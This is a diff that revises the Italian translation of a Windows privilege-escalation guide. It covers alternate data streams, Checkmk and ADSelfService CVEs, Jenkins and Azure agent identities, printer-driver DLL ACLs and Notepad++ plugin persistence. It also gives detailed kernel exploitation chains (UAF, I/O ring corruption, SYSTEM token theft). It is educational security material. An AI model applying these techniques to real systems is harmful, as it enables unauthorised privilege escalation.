+In NTFS, un file leggibile può avere un flusso denominato `:$DATA`, il cui contenuto non viene mostrato da un normale elenco di directory. Per un insieme piccolo e pertinente di backup o file di configurazione accessibili, controlla **i nomi e le dimensioni** dei flussi prima di aprirne il contenuto; Windows li espone tramite [`FindFirstStreamW` / `FindNextStreamW`](https://learn.microsoft.com/en-us/windows/win32/fileio/file-streams), e PowerShell tramite [`Get-Item -Stream *`](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.management/get-item). Un nome di flusso che suggerisce la presenza di un segreto è solo un indizio. Verifica l'accesso effettivo in lettura al file, il supporto del filesystem per i flussi, se il flusso contiene credenziali utilizzabili e a quale account consentono effettivamente di autenticarsi. Durante l'enumerazione ordinaria, evita scansioni ricorsive dei flussi e di stamparne il contenuto.
 
-## Input helper di Windows Driver Kit pianificati
+## <span class="translation-source-anchor" id="scheduled-windows-driver-kit-helper-inputs"></span>Input di supporto pianificati di Windows Driver Kit
 
-Il Windows Driver Kit opzionale include `StandaloneRunner.exe`, che può usare `command.txt`, `reboot.rsf` e un file di progetto `working\rsf.rsf` dalla propria directory di esecuzione. Un'attività pianificata o un servizio che avvia questo helper con un account privilegiato può trasformare l'accesso in scrittura a basso privilegio a questi input in esecuzione di comandi nel contesto di quell'account, anche quando il file eseguibile dell'helper è protetto. Verifica che il consumer privilegiato usi entrambi i file sidecar e che **entrambi** possano essere creati o modificati; trovare solo l'helper non è sufficiente.
+Windows Driver Kit, disponibile facoltativamente, include `StandaloneRunner.exe`, che può usare `command.txt`, `reboot.rsf` e un file di progetto `working\rsf.rsf` dalla propria directory di esecuzione. Un'attività pianificata o un servizio che avvia questo programma di supporto con un account privilegiato può trasformare l'accesso in scrittura a basso privilegio su questi input nell'esecuzione di comandi nel contesto di quell'account, anche se il file eseguibile del programma è protetto. Verifica quale processo privilegiato li utilizza e che **entrambi** i file ausiliari possano essere creati o modificati; individuare il programma di supporto da solo non è sufficiente.
 
-Per un'attività pianificata, controlla la [`WorkingDirectory`](https://learn.microsoft.com/en-us/windows/win32/taskschd/execaction-workingdirectory) dell'azione e gli ACL dei due percorsi dei file sidecar. Se l'attività non specifica una directory di lavoro, la directory dell'eseguibile è solo una pista da verificare, non la prova di dove l'attività legga i propri input. Deve inoltre essere soddisfatto il prerequisito del file di lavoro del progetto. Controlla il principal effettivo dell'attività, senza presumere che venga eseguita come SYSTEM.
+Per un'attività pianificata, esamina il [`WorkingDirectory`](https://learn.microsoft.com/en-us/windows/win32/taskschd/execaction-workingdirectory) dell'azione e gli ACL dei due percorsi dei file ausiliari. Se l'attività non specifica una directory di lavoro, quella dell'eseguibile è solo un indizio da verificare, non la prova della posizione da cui l'attività legge i suoi input. È inoltre necessario soddisfare il prerequisito del file di lavoro del progetto. Controlla l'effettivo account dell'attività, invece di presumere che venga eseguita come SYSTEM.
 
-## Applicazioni
+## <span class="translation-source-anchor" id="applications"></span>Applicazioni
 
-### Applicazioni installate
+### <span class="translation-source-anchor" id="installed-applications"></span>Applicazioni installate
 
-Controlla i **permessi dei file binari** (potresti riuscire a sovrascriverne uno ed elevare i privilegi) e delle **cartelle** ([DLL Hijacking](dll-hijacking/index.html)).
+Controlla le **autorizzazioni sui file binari** (potresti riuscire a sovrascriverne uno e a elevare i privilegi) e quelle sulle **cartelle** ([DLL Hijacking](dll-hijacking/index.html)).
 
 ```bash
 dir /a "C:\Program Files"
@@ -997,35 +997,35 @@ Get-ChildItem 'C:\Program Files', 'C:\Program Files (x86)' | ft Parent,Name,Last
 Get-ChildItem -path Registry::HKEY_LOCAL_MACHINE\SOFTWARE | ft Name
 ```
 
-#### Percorso di riparazione dell’agente Windows Checkmk
+#### <span class="translation-source-anchor" id="checkmk-windows-agent-repair-path"></span>Percorso di riparazione dell'agente Windows di Checkmk
 
-[CVE-2024-0670](https://checkmk.com/werk/16361) interessa le versioni meno recenti degli agenti Windows Checkmk, che scrivevano file di comando in `C:\Windows\Temp` e, se la sostituzione non riusciva, eseguivano un file preesistente protetto dalla scrittura. Il vendor ha risolto il problema nelle versioni 2.1.0p40, 2.2.0p23, 2.3.0b1 e 2.4.0b1. Verifica la versione completa installata e se l’operazione interessata dell’agente può essere eseguita; un’etichetta che indica solo il ramo, come `2.1`, non permette di stabilire se il sistema è esposto. L’enumerazione può controllare la versione, lo stato del servizio e i permessi di Temp senza creare file o attivare comandi dell’agente.
+[CVE-2024-0670](https://checkmk.com/werk/16361) riguarda le versioni meno recenti degli agenti Windows di Checkmk, che scrivevano file di comandi in `C:\Windows\Temp` e poi eseguivano un file preesistente protetto dalla scrittura quando la sostituzione non riusciva. Il fornitore ha corretto il problema nelle versioni 2.1.0p40, 2.2.0p23, 2.3.0b1 e 2.4.0b1. Controlla la versione completa della patch installata e se l'operazione dell'agente interessata può essere eseguita; un'indicazione che riporta solo il ramo, come `2.1`, non consente di stabilire l'esposizione. L'enumerazione può esaminare la versione, lo stato del servizio e le autorizzazioni di Temp senza creare file né attivare comandi dell'agente.
 
-#### Verifica del servizio SAML di ADSelfService Plus
+#### <span class="translation-source-anchor" id="adselfservice-plus-saml-service-review"></span>Verifica del servizio SAML di ADSelfService Plus
 
-[CVE-2022-47966](https://www.manageengine.com/security/advisory/CVE/cve-2022-47966.html) interessava ADSelfService Plus build 6210 e precedenti; il vendor ha risolto il problema nella build 6211. È rilevante solo se SAML SSO **è o è stato** abilitato. Una voce relativa al prodotto installato o il percorso di un servizio sono quindi indizi, non una conferma della vulnerabilità: verifica la build esatta, la cronologia della configurazione SAML, la raggiungibilità in rete del servizio e l’account con cui viene eseguito. L’esecuzione di codice tramite il servizio eredita i privilegi di quell’account; per essere eseguita come SYSTEM, l’istanza deve essere eseguita come SYSTEM. Un file `OfflineBackup_*.ezip` leggibile nella directory Backup del prodotto è un indizio distinto relativo a un backup cifrato, non una prova della disponibilità di credenziali utilizzabili o della presenza di questa vulnerabilità SAML. Durante la normale enumerazione, annotane il percorso e i diritti di accesso senza estrarne il contenuto.
+[CVE-2022-47966](https://www.manageengine.com/security/advisory/CVE/cve-2022-47966.html) riguardava la build 6210 e le versioni precedenti di ADSelfService Plus; il fornitore ha corretto il problema nella build 6211. È rilevante solo se SAML SSO **è o è stato** abilitato. Una voce di prodotto installato o il percorso di un servizio sono quindi indizi, non una valutazione definitiva della vulnerabilità: verifica la build esatta, la cronologia della configurazione SAML, la raggiungibilità del servizio in rete e l'account con cui viene eseguito. L'esecuzione di codice tramite il servizio eredita i privilegi di quell'account; l'esecuzione con privilegi SYSTEM richiede un'istanza avviata come SYSTEM. Un file `OfflineBackup_*.ezip` leggibile nella directory Backup del prodotto costituisce un indizio distinto relativo a un backup crittografato, non la prova della presenza di credenziali utilizzabili né di questa vulnerabilità SAML. Durante la normale enumerazione, annotane il percorso e i diritti di accesso senza estrarne il contenuto.
 
-#### Jenkins: limiti tra controller e account di dominio
+#### <span class="translation-source-anchor" id="jenkins-controller-and-domain-account-boundaries"></span>Confini tra controller Jenkins e account di dominio
 
-Su un controller Jenkins Windows, distingui il permesso di creare o configurare un job dal permesso di avviarlo: [Jenkins li documenta come diritti separati: `Job/Create`, `Job/Configure` e `Job/Build`](https://www.jenkins.io/doc/book/security/access-control/permissions/). Una pianificazione configurata o un trigger remoto possono fornire un altro modo per avviare una build, ma verifica che siano abilitati e che la build venga effettivamente eseguita. L’esecuzione avviene con l’identità del controller o dell’agent selezionato; una credenziale salvata è utilizzabile solo se il job può accedere al relativo ambito. Separatamente, verifica l’accesso ai metadati di `JENKINS_HOME`: Jenkins conserva materiale di credenziali e chiavi di cifratura in `credentials.xml`, `secrets/hudson.util.Secret` e `secrets/master.key` ([archiviazione dei segreti in Jenkins](https://www.jenkins.io/doc/developer/security/secrets/)). La loro sola presenza non rivela una password; verifica **l’accesso in lettura ai file necessari** e un percorso distinto di riutilizzo dell’account, senza stampare segreti in output condivisi. Se quell’account dispone di un diritto di scrittura su `scriptPath` dell’oggetto utente AD, verifica che il percorso dello script sia scrivibile e che esista un effettivo accesso o un processo pianificato che lo esegua come utente target prima di considerarlo un’esecuzione tra utenti diversi. Qualsiasi ulteriore controllo dei gruppi richiede la verifica separata dei diritti AD effettivi.
+Su un controller Jenkins Windows, distingui il permesso di creare o configurare un job da quello di avviarlo: [Jenkins documenta questi diritti separatamente come `Job/Create`, `Job/Configure` e `Job/Build`](https://www.jenkins.io/doc/book/security/access-control/permissions/). Una pianificazione configurata o un trigger remoto può offrire un'altra modalità di compilazione, ma verifica che sia abilitata e che la compilazione venga effettivamente eseguita. L'esecuzione avviene con l'identità del controller o dell'agente selezionato; una credenziale archiviata è utilizzabile solo se il job può accedere al suo ambito. Esamina separatamente l'accesso ai metadati di `JENKINS_HOME`: Jenkins conserva le credenziali e le chiavi di crittografia in `credentials.xml`, `secrets/hudson.util.Secret` e `secrets/master.key` ([archiviazione dei segreti di Jenkins](https://www.jenkins.io/doc/developer/security/secrets/)). La loro sola presenza non rivela una password; verifica **l'accesso in lettura ai file richiesti** e un percorso distinto per il riutilizzo dell'account, senza stampare segreti in output condivisi. Se quell'account dispone del diritto di scrittura su `scriptPath` dell'oggetto utente AD, verifica che il percorso dello script sia scrivibile e che esista un accesso effettivo o un processo pianificato che venga eseguito come utente di destinazione, prima di considerarlo un'esecuzione come un altro utente. Un ulteriore controllo dei gruppi richiede la verifica separata dei diritti AD effettivi.
 
-#### Identità degli agent self-hosted di Azure Pipelines
+#### <span class="translation-source-anchor" id="azure-pipelines-self-hosted-agent-identity"></span>Identità degli agenti self-hosted di Azure Pipelines
 
-Per un progetto Azure DevOps Server o Azure Pipelines, distingui il permesso di **creare o modificare** una pipeline dal permesso di **accodarla** e usare il pool di agent selezionato; [Microsoft documenta separatamente i permessi delle pipeline](https://learn.microsoft.com/en-us/azure/devops/pipelines/policies/permissions?view=azure-devops) e [l’autorizzazione dei pool](https://learn.microsoft.com/en-us/azure/devops/pipelines/agents/pools-queues?view=azure-devops). Se un account con privilegi inferiori può inviare uno script step ed eseguire quella pipeline su un agent Windows self-hosted, lo step viene eseguito con l’[account del sistema operativo configurato per l’agent](https://learn.microsoft.com/azure/devops/pipelines/agents/agents). Prima di affermare che si verifica una transizione tra utenti diversi o a SYSTEM, verifica la pipeline esatta, le restrizioni su branch e risorse, il pool autorizzato, il job eseguibile e l’identità del servizio dell’agent. Un agent installato, un ruolo di progetto o l’accesso in scrittura al repository sono solo indizi; durante l’enumerazione passiva, esamina i permessi e i metadati locali del servizio senza avviare una build.
+Per un progetto Azure DevOps Server o Azure Pipelines, distingui l'autorizzazione a **creare o modificare** una pipeline da quella di **accodarla** e usare il pool di agenti selezionato; [Microsoft documenta separatamente le autorizzazioni delle pipeline](https://learn.microsoft.com/en-us/azure/devops/pipelines/policies/permissions?view=azure-devops) e [l'autorizzazione dei pool](https://learn.microsoft.com/en-us/azure/devops/pipelines/agents/pools-queues?view=azure-devops). Se un account con privilegi inferiori può inviare un passaggio script ed eseguire la pipeline su un agente Windows self-hosted, il passaggio viene eseguito come [account del sistema operativo configurato per l'agente](https://learn.microsoft.com/azure/devops/pipelines/agents/agents). Verifica la pipeline esatta, le restrizioni su branch e risorse, il pool autorizzato, il job eseguibile e l'identità del servizio dell'agente prima di affermare che vi sia un passaggio a un altro utente o a SYSTEM. Un agente installato, un ruolo di progetto o l'accesso in scrittura al repository, da soli, costituiscono soltanto un indizio; esamina le autorizzazioni e i metadati locali del servizio senza avviare una compilazione durante l'enumerazione passiva.
 
-#### Credenziali di Microsoft Entra Connect Sync
+#### <span class="translation-source-anchor" id="microsoft-entra-connect-sync-credentials"></span>Credenziali di Microsoft Entra Connect Sync
 
-[Microsoft distingue](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/reference-connect-accounts-permissions) l’**account del servizio ADSync**, che esegue il servizio di sincronizzazione e accede al database SQL, dall’**account del connettore AD DS**, i cui permessi nella directory dipendono dalle funzionalità di sincronizzazione configurate. Le credenziali del connettore sono archiviate cifrate nel database, con il materiale delle chiavi [protetto da DPAPI nell’ambito dell’account del servizio ADSync](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/concept-adsync-service-account). La sola presenza di un servizio di sincronizzazione installato, di un gruppo dal nome che suggerisce privilegi di amministratore locale o dell’accesso al database non dimostra che le credenziali siano decifrabili o che sia possibile elevare i privilegi nel dominio. Esamina separatamente i diritti di lettura effettivi sul database, l’accesso alle chiavi e all’account del servizio, la struttura dell’installazione e di SQL, l’identità configurata per il connettore e i privilegi AD effettivi di tale identità. La normale enumerazione dovrebbe mostrare solo i metadati del servizio e degli accessi, senza interrogare o stampare i segreti archiviati.
+[Microsoft distingue](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/reference-connect-accounts-permissions) l'**account del servizio ADSync**, che esegue il servizio di sincronizzazione e accede al relativo database SQL, dall'**account del connettore AD DS**, le cui autorizzazioni nella directory dipendono dalle funzionalità di sincronizzazione configurate. Le credenziali del connettore sono archiviate in forma crittografata nel database, con materiale crittografico [protetto da DPAPI nell'ambito dell'account del servizio ADSync](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/concept-adsync-service-account). La sola presenza di un servizio di sincronizzazione installato, di un gruppo dal nome che suggerisce privilegi amministrativi locali o dell'accesso al database non dimostra che una credenziale sia decifrabile né che sia possibile elevare i privilegi nel dominio. Esamina separatamente i diritti effettivi di lettura del database, l'accesso all'account del servizio e alle chiavi, la disposizione dell'installazione e di SQL, l'identità configurata del connettore e i privilegi AD effettivi di tale identità. L'enumerazione ordinaria dovrebbe mostrare solo metadati del servizio e degli accessi, senza interrogare né stampare i segreti archiviati.
 
-#### Permessi delle DLL di supporto dei driver di stampa
+#### <span class="translation-source-anchor" id="printer-driver-support-dll-permissions"></span>Autorizzazioni delle DLL di supporto dei driver di stampa
 
-Un driver di stampa installato può conservare DLL di supporto in `C:\ProgramData` e caricarle in un processo di stampa con privilegi superiori. Esamina gli ACL della directory esatta del driver e delle DLL, incluse le directory principali e i reparse point, anche se l’enumerazione WMI delle stampanti non è consentita. Per il [problema del driver di stampa Ricoh CVE-2019-19363](https://www.ricoh.com/info/2020/0122_1), il percorso segnalato era `C:\ProgramData\RICOH_DRV\<driver>\_common\dlz`; [la divulgazione originale](https://www.pentagrid.ch/de/blog/local-privilege-escalation-in-ricoh-printer-drivers-for-windows-cve-2019-19363/) descrive il caricamento di DLL da parte di `PrintIsolationHost.exe`. Un ACL scrivibile è solo un indizio: verifica l’effettivo accesso in scrittura dopo aver considerato le voci di negazione, che il driver interessato sia installato e carichi il file con un’identità privilegiata, e se il driver aggiornato o il programma di sicurezza del vendor abbiano risolto il problema dell’installazione. Non dedurre la vulnerabilità dal solo nome della directory o dalla versione del driver.
+Un driver di stampa installato può conservare DLL di supporto in `C:\ProgramData` e caricarle in un processo di stampa con privilegi più elevati. Esamina le ACL della directory esatta del driver e delle DLL, incluse le directory principali e i punti di rianalisi, anche se l'enumerazione WMI delle stampanti è negata. Per il [problema CVE-2019-19363 relativo al driver di stampa Ricoh](https://www.ricoh.com/info/2020/0122_1), il percorso segnalato era `C:\ProgramData\RICOH_DRV\<driver>\_common\dlz`; [la divulgazione originale](https://www.pentagrid.ch/de/blog/local-privilege-escalation-in-ricoh-printer-drivers-for-windows-cve-2019-19363/) descrive il caricamento di DLL da parte di `PrintIsolationHost.exe`. Un ACL scrivibile è solo un indizio: verifica l’effettivo accesso in scrittura dopo le voci di diniego, che il driver pertinente sia installato e carichi il file con un’identità privilegiata e se il driver aggiornato del fornitore o il programma di sicurezza abbiano corretto l’installazione. Non dedurre la presenza di una vulnerabilità dal solo nome della directory o dalla versione del driver.
 
-### Permessi di scrittura
+### <span class="translation-source-anchor" id="write-permissions"></span>Permessi di scrittura
 
-Verifica se puoi modificare un file di configurazione per leggere un file speciale o un binario che verrà eseguito da un account Administrator (schedtasks).
+Verifica se puoi modificare un file di configurazione per leggere un file speciale oppure modificare un file binario che verrà eseguito con un account di amministratore (attività pianificate).
 
-Un modo per individuare permessi deboli su cartelle e file nel sistema è eseguire:
+Un modo per individuare permessi deboli su cartelle/file nel sistema è eseguire:
 
 ```bash
 accesschk.exe /accepteula
@@ -1050,27 +1050,27 @@ Get-ChildItem 'C:\Program Files\*','C:\Program Files (x86)\*' | % { try { Get-Ac
 Get-ChildItem 'C:\Program Files\*','C:\Program Files (x86)\*' | % { try { Get-Acl $_ -EA SilentlyContinue | Where {($_.Access|select -ExpandProperty IdentityReference) -match 'BUILTIN\Users'} } catch {}}
 ```
 
-### Persistenza/esecuzione tramite caricamento automatico dei plugin di Notepad++
+### <span class="translation-source-anchor" id="notepad-plugin-autoload-persistenceexecution"></span>Persistenza/esecuzione tramite caricamento automatico dei plug-in di Notepad++
 
-Notepad++ carica automaticamente qualsiasi DLL di plugin presente nelle sottocartelle `plugins`. Se è disponibile un'installazione portatile/copia scrivibile, inserire un plugin malevolo consente l'esecuzione automatica del codice all'interno di `notepad++.exe` a ogni avvio (anche da `DllMain` e dai callback dei plugin).
+Notepad++ carica automaticamente qualsiasi DLL di plug-in presente nelle sottocartelle `plugins`. Se è presente un’installazione portatile o copiata scrivibile, inserire un plug-in malevolo consente l’esecuzione automatica di codice all’interno di `notepad++.exe` a ogni avvio (anche da `DllMain` e dai callback dei plug-in).
 
 {{#ref}}
 notepad-plus-plus-plugin-autoload-persistence.md
 {{#endref}}
 
-### Esecuzione all'avvio
+### <span class="translation-source-anchor" id="run-at-startup"></span>Esecuzione all’avvio
 
-**Verifica se puoi sovrascrivere una voce di registro o un file binario che verrà eseguito da un altro utente.**\
-**Leggi** la **pagina seguente** per saperne di più sulle interessanti **posizioni di autorun per l'escalation dei privilegi**:
+**Verifica se puoi sovrascrivere una voce del registro o un file binario che verrà eseguito da un altro utente.**\
+**Leggi** la **pagina seguente** per saperne di più sulle **posizioni di esecuzione automatica interessanti per elevare i privilegi**:
 
 
 {{#ref}}
 privilege-escalation-with-autorun-binaries.md
 {{#endref}}
 
-### Driver
+### <span class="translation-source-anchor" id="drivers"></span>Driver
 
-Cerca driver di terze parti potenzialmente **strani/vulnerabili**
+Cerca driver **di terze parti insoliti/vulnerabili**
 
 ```bash
 driverquery
@@ -1078,7 +1078,7 @@ driverquery.exe /fo table
 driverquery /SI
 ```
 
-Se un driver espone una primitiva arbitraria di lettura/scrittura del kernel (comune negli handler IOCTL progettati male), è possibile ottenere privilegi elevati sottraendo direttamente un token SYSTEM dalla memoria del kernel.<sup>[[13]](#references)</sup> Vedi la tecnica passo passo qui:
+Se un driver espone una primitiva arbitraria di lettura/scrittura nel kernel (frequente nei gestori IOCTL progettati male), puoi elevare i privilegi sottraendo direttamente un token SYSTEM dalla memoria del kernel.<sup>[[13]](#references)</sup> Consulta qui la tecnica passo passo:
 
 {{#ref}}
 arbitrary-kernel-rw-token-theft.md
@@ -1094,11 +1094,13 @@ kernel-mode-file-access-check-bypass.md
 
 Materiale correlato sullo sfruttamento del kernel di Windows:
 
-Per un caso di ring buffer in modalità kernel con registri di lettura/scrittura modificabili dall'utente, vedi la [variante USB MIDI con streaming in loop](../../binary-exploitation/array-indexing.md#kernel-driver-variant-usb-midi-looped-streaming).
+Per un caso di ring buffer in modalità kernel con registri di lettura/scrittura modificabili dall’utente, consulta la [variante USB MIDI con flusso in loop](../../binary-exploitation/array-indexing.md#kernel-driver-variant-usb-midi-looped-streaming).
 
 {{#ref}}
 ../../binary-exploitation/windows-kernel-type-confusion-to-npfs-arbitrary-rw.md
 {{#endref}}
+
+Per i bug di race condition in cui la chiamata vulnerabile apre un percorso Object Manager controllato dall’aggressore, rallentare deliberatamente la ricerca (usando componenti di lunghezza massima o catene di directory profonde) può estendere la finestra da microsecondi a decine di microsecondi:
 
 {{#ref}}
 kernel-race-condition-object-manager-slowdown.md
@@ -1112,17 +1114,17 @@ kernel-race-condition-object-manager-slowdown.md
 ../../binary-exploitation/windows-kernel-exploitation/usb-midi-packet-size-pool-overflow.md
 {{#endref}}
 
-#### UAF nelle code cancel-safe, divulgazioni del paged pool e pivot tramite I/O ring
+#### <span class="translation-source-anchor" id="cancel-safe-queue-uafs-paged-pool-disclosures-and-io-ring-pivots"></span>UAF di code cancel-safe, divulgazioni del paged pool e pivot tramite I/O ring
 
-Alcune catene LPE nel kernel di Windows possono essere create combinando due bug singolarmente deboli: una **race sulla durata di una cancel-safe queue** che libera una richiesta/CBD mentre il lock della queue è ancora acquisito e una divulgazione dovuta al **rilascio del lock prima della copia**, che causa il leak di un'allocazione liberata del paged pool durante `RtlCopyToUser`.<sup>[[29]](#references)</sup>
+Alcune catene LPE del kernel di Windows possono essere costruite combinando due bug singolarmente deboli: una **race condition sulla durata di una coda cancel-safe** che libera una richiesta/CBD mentre il lock della coda è ancora acquisito e una **divulgazione dovuta al rilascio del lock prima della copia** che rivela un’allocazione liberata del paged pool durante `RtlCopyToUser`.<sup>[[29]](#references)</sup>
 
-Note di auditing e sfruttamento:
+Note di audit e sfruttamento:
 
-- **Liberazione con lock acquisito + cancellazione successiva**: cerca un percorso di successo che esegue **Acquire -> CompleteRequest/free -> Release**, mentre il percorso di cancellazione esegue **Acquire -> RemoveIo(stale pointer) -> Release -> CompleteCanceledIo**. Se il percorso di successo raggiunge `FltCompletePendedPreOperation` / `FltpFreeIrpCtrl` prima di rilasciare il lock CBDQ/CSQ, un thread bloccato in `NtCancelIoFileEx -> IopCsqCancelRoutine` può riprendere in seguito e passare un `PFLT_CALLBACK_DATA` liberato alla callback di rimozione del driver.
-- **Riutilizza l'oggetto della queue liberato** con un'allocazione del paged pool controllata dall'attaccante e di dimensioni identiche. Le Data Queue Entries di `NPFS` sono utili perché il payload e la dimensione sono controllabili e in seguito è possibile esaminarle con operazioni di lettura/peek sulle pipe. Se l'oggetto liberato contiene link a liste, sovrascrivili con una **lista ciclica di nodi di richiesta fittizi nella memoria utente**, in modo che il driver elabori ripetutamente strutture di richiesta definite dall'attaccante invece di fermarsi al nodo iniziale originale della lista.
-- **Trasforma una scrittura prevedibile**: se la richiesta fittizia reindirizza un puntatore a un contesto annidato usato dalle scritture di bookkeeping (timestamp / QPC / campi adiacenti al refcount), potresti ottenere una scrittura nel kernel **con indirizzo controllabile ma valore non controllabile**. In tal caso, punta al campo **length/size** di un oggetto del pool spruzzato invece che a un puntatore finale a codice/dati, poi enumera lo spray finché l'oggetto corrotto non consente una **lettura out-of-bounds del paged pool**.
-- **Schema di divulgazione sfruttabile con una race**: qualsiasi syscall che esegue `ptr = obj->Buffer; unlock(obj); RtlCopyToUser(dst, ptr, size)` è un candidato ideale. L'affidabilità aumenta se l'attaccante può ingrandire il buffer copiato (ad esempio aggiungendo molte voci di lista/risorsa che aumentano la dimensione finale dell'allocazione del serializer), perché una copia più lunga amplia la finestra di sostituzione senza necessariamente mandare in crash il sistema.
-- **Target di riempimento con molti puntatori**: gli array di buffer registrati di Windows **I/O ring** sono ottimi target per la divulgazione, perché la dimensione del loro paged pool è controllabile dall'attaccante (`8 * regBufferCnt`) e ogni elemento è un puntatore del kernel a un `_IOP_MC_BUFFER_ENTRY`. Fai il leak di uno di questi array, recupera il `IORING_OBJECT` circostante, poi corrompi **`RegBuffers`** e **`RegBuffersCount`** in modo che le successive operazioni I/O ring usino voci create dall'attaccante e forniscano lettura/scrittura arbitraria del kernel. Se l'unica scrittura disponibile assegna un byte stabile (ad esempio da `KUSER_SHARED_DATA+0x14`), usa **scritture non allineate sovrapposte** per costruire un puntatore utente composto da byte ripetuti, come `0x0101010101010101`, mappalo con `VirtualAlloc` e colloca lì l'array di buffer registrati contraffatto.<sup>[[30]](#references)</sup>
+- **Libera mentre il lock è acquisito e annulla in seguito**: cerca un percorso di successo che esegua **Acquire -> CompleteRequest/free -> Release** mentre il percorso di annullamento esegue **Acquire -> RemoveIo(stale pointer) -> Release -> CompleteCanceledIo**. Se il percorso di successo raggiunge `FltCompletePendedPreOperation` / `FltpFreeIrpCtrl` prima di rilasciare il lock CBDQ/CSQ, un thread bloccato in `NtCancelIoFileEx -> IopCsqCancelRoutine` può riprendere in seguito e passare un `PFLT_CALLBACK_DATA` già liberato al callback di rimozione del driver.
+- **Riutilizza l’oggetto della coda liberato** con un’allocazione del paged pool controllata dall’aggressore e della stessa dimensione. Le voci della coda dati di `NPFS` sono utili perché il payload e le dimensioni sono controllabili e in seguito è possibile esaminarle con operazioni di lettura/peek sulla pipe. Se l’oggetto liberato contiene collegamenti a una lista, sovrascrivili con un **elenco circolare di nodi di richiesta fittizi in memoria utente** , in modo che il driver elabori ripetutamente strutture di richiesta definite dall’aggressore invece di terminare alla testa originale della lista.
+- **Trasforma una scrittura prevedibile**: se la richiesta fittizia reindirizza un puntatore di contesto annidato usato dalle scritture di gestione (timestamp / QPC / campi adiacenti al contatore di riferimenti), potresti ottenere una scrittura nel kernel **con indirizzo controllabile ma valore non controllabile** . In tal caso, puntate al campo **length/size** di un oggetto del pool sprayato, invece che a un puntatore finale a codice/dati, quindi enumerate lo spray finché l'oggetto corrotto non produce una **lettura fuori dai limiti dal pool paginato**.
+- **Schema di divulgazione sfruttabile tramite race**: qualsiasi chiamata di sistema che esegue `ptr = obj->Buffer; unlock(obj); RtlCopyToUser(dst, ptr, size)` è un candidato promettente. L'affidabilità aumenta quando l'attaccante può ingrandire il buffer copiato (per esempio aggiungendo molte voci di elenco/risorse che aumentano la dimensione finale dell'allocazione del serializzatore), perché una copia più lunga amplia la finestra di sostituzione senza necessariamente mandare in crash la macchina.
+- **Obiettivi di refill ricchi di puntatori**: gli array di buffer registrati di **I/O ring** di Windows sono ottimi obiettivi per la divulgazione, perché la dimensione nel pool paginato è controllata dall'attaccante (`8 * regBufferCnt`) e ogni elemento è un puntatore del kernel a un `_IOP_MC_BUFFER_ENTRY`. Fate trapelare uno di questi array, recuperate il `IORING_OBJECT` circostante, quindi corrompete **`RegBuffers`** e **`RegBuffersCount`** , in modo che le operazioni successive dell'I/O ring usino voci contraffatte dall'attaccante e consentano letture/scritture arbitrarie nel kernel. Se l'unica scrittura disponibile produce un byte stabile (per esempio da `KUSER_SHARED_DATA+0x14`), usate **scritture non allineate sovrapposte** per creare un puntatore utente con byte ripetuti, ad esempio `0x0101010101010101`, mappatelo con `VirtualAlloc`, e collocatevi l'array di buffer registrati contraffatto.<sup>[[30]](#references)</sup>
 
 Indicatori utili per il debugging:
 
@@ -1133,33 +1135,33 @@ RtlCopyToUser after releasing the object lock
 ExAllocatePool2(..., 8 * regBufferCnt, 'BRrI')-style variable-sized pointer arrays
 ```
 
-Una volta ottenuto arbitrary kernel read/write tramite l’I/O ring corrotto, ruba un token SYSTEM usando il workflow standard post-primitive:
+Una volta ottenute lettura/scrittura arbitrarie nel kernel tramite l'I/O ring corrotto, sottraete un token SYSTEM usando la procedura standard successiva all'ottenimento della primitiva:
 
 {{#ref}}
 arbitrary-kernel-rw-token-theft.md
 {{#endref}}
 
-#### Primitive di corruzione della memoria degli hive del registro
+#### <span class="translation-source-anchor" id="registry-hive-memory-corruption-primitives"></span>Primitive di corruzione della memoria degli hive del Registro
 
-Le vulnerabilità moderne degli hive consentono di predisporre layout deterministici, sfruttare discendenti scrivibili di HKLM/HKU e convertire la corruzione dei metadati in overflow del paged pool del kernel senza un driver personalizzato. Scopri qui l’intera catena:
+Le vulnerabilità moderne degli hive permettono di predisporre layout deterministici, sfruttare discendenti scrivibili di HKLM/HKU e trasformare la corruzione dei metadati in overflow del pool paginato del kernel senza un driver personalizzato. Scoprite qui l'intera catena:
 
 {{#ref}}
 windows-registry-hive-exploitation.md
 {{#endref}}
 
-#### Type confusion in modalità diretta di `RtlQueryRegistryValues` tramite percorsi controllati dall’attaccante
+#### <span class="translation-source-anchor" id="rtlqueryregistryvalues-direct-mode-type-confusion-from-attacker-controlled-paths"></span>Confusione di tipo in modalità diretta di `RtlQueryRegistryValues` tramite percorsi controllati dall'attaccante
 
-Alcuni driver accettano un percorso del registro dallo userland, verificano solo che sia una stringa UTF-16 valida e poi chiamano `RtlQueryRegistryValues(RTL_REGISTRY_ABSOLUTE, userPath, ...)` con `RTL_QUERY_REGISTRY_DIRECT` e una variabile scalare sullo stack, come `int readValue`. Se manca `RTL_QUERY_REGISTRY_TYPECHECK`, `EntryContext` viene interpretato in base al tipo **effettivo** del registro, non al tipo previsto dallo sviluppatore.
+Alcuni driver accettano un percorso del Registro dall'area utente, verificano soltanto che sia una stringa UTF-16 valida e poi chiamano `RtlQueryRegistryValues(RTL_REGISTRY_ABSOLUTE, userPath, ...)` con `RTL_QUERY_REGISTRY_DIRECT` e una variabile scalare sullo stack, come `int readValue`. Se manca `RTL_QUERY_REGISTRY_TYPECHECK`, `EntryContext` viene interpretato in base al **tipo effettivo** del valore nel Registro, non al tipo previsto dallo sviluppatore.
 
-Questo consente di ottenere due primitive utili:<sup>[[24]](#references)[[25]](#references)</sup>
+Questo crea due primitive utili:<sup>[[24]](#references)[[25]](#references)</sup>
 
-- **Deputy confuso / oracle**: un percorso assoluto `\Registry\...` controllato dall’utente permette al driver di interrogare chiavi scelte dall’attaccante, rivelarne l’esistenza tramite codici di ritorno/log e, talvolta, leggere valori a cui il chiamante non potrebbe accedere direttamente.
-- **Corruzione della memoria del kernel**: una destinazione scalare come `&readValue` può subire una type confusion come `REG_QWORD`, `UNICODE_STRING` o un buffer binario di dimensione specifica, a seconda del tipo del valore del registro.
+- **Confused deputy / oracolo**: un percorso assoluto `\Registry\...` controllato dall'utente permette al driver di interrogare chiavi scelte dall'attaccante, rivelarne l'esistenza tramite codici di ritorno/log e, talvolta, leggere valori a cui il chiamante non potrebbe accedere direttamente.
+- **Corruzione della memoria del kernel**: una destinazione scalare come `&readValue` viene interpretata erroneamente come `REG_QWORD`, `UNICODE_STRING` o buffer binario di dimensione variabile, a seconda del tipo del valore nel Registro.
